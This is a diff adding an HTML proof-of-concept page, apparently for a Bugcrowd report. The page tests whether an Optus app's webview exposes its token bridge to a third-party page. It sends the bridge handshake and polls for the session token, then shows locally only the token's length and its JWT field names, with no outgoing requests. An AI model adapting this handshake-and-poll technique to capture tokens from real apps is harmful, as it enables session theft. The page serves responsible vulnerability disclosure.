@@ -1,0 +1,40 @@
+<!doctype html>
+<html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>Bugcrowd PoC (samarl3)</title>
+<style>body{font:16px sans-serif;padding:16px}h2{color:#b00}.k{font-family:monospace}li{margin:6px 0}</style></head>
+<body>
+<h2>Third-party page (not Optus)</h2>
+<p>Origin: <b class="k" id="o"></b></p>
+<ul id="r"></ul>
+<p style="color:#666">Bugcrowd PoC by samarl3. This page only displays results locally. It sends nothing anywhere and never shows the token value.</p>
+<script>
+// Local-only check: no fetch/XHR/beacons/images to anywhere.
+const r = document.getElementById('r');
+document.getElementById('o').textContent = location.origin;
+const add = (t) => { const li = document.createElement('li'); li.textContent = t; r.appendChild(li); };
+add('MoaWebTokenJsBridge exposed to this page: ' + (typeof window.MoaWebTokenJsBridge !== 'undefined'));
+add('BlobDownloader exposed to this page: ' + (typeof window.BlobDownloader !== 'undefined'));
+try { window.MoaWebTokenJsBridge.onClientReady('VIP_SHOP_PAGE_READY_ACK'); add('Sent page-ready handshake'); }
+catch (e) { add('Handshake failed: ' + e.message); }
+let n = 0;
+const t = setInterval(() => {
+  n++;
+  const tok = window.vipshop && window.vipshop.token;
+  if (tok || n > 20) {
+    clearInterval(t);
+    if (!tok) { add('No token received after ' + n / 2 + 's'); return; }
+    const s = String(tok);
+    add('TOKEN RECEIVED by third-party page: yes');
+    add('Token length: ' + s.length + ' chars');
+    const parts = s.split('.');
+    if (parts.length === 3) {
+      try {
+        const b = (x) => JSON.parse(atob(x.replace(/-/g, '+').replace(/_/g, '/')));
+        add('Looks like a JWT. Header field names: ' + Object.keys(b(parts[0])).join(', '));
+        add('Claim names (values hidden): ' + Object.keys(b(parts[1])).join(', '));
+      } catch (e) { add('JWT-shaped, could not decode field names'); }
+    } else { add('Not JWT-shaped (' + parts.length + ' dot-separated parts)'); }
+    add('Other window.vipshop keys: ' + Object.keys(window.vipshop).filter(k => k !== 'token').join(', '));
+  }
+}, 500);
+</script>
+</body></html>
